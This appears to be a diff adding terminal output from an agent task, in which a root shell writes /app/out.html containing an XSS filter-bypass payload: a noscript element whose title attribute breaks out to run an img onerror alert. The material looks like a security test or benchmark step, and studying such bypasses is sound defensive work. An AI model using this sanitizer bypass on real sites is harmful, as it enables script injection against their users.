@@ -1,0 +1,15 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cat > /app/out.html << 'EOF'
+> <!DOCTYPE html>
+> <html>
+> <head>
+>     <title>XSS Bypass Test</title>
+> </head>
+> <body>
+>     <h1>Testing XSS Bypass</h1>
+>     <noscript><p title="</noscript><img src=x onerror=alert('XSS')><noscript>">test</p></noscript>
+> </body>
+> </html>
+> EOF
+root@bd9f6b5d4ed8:/app#
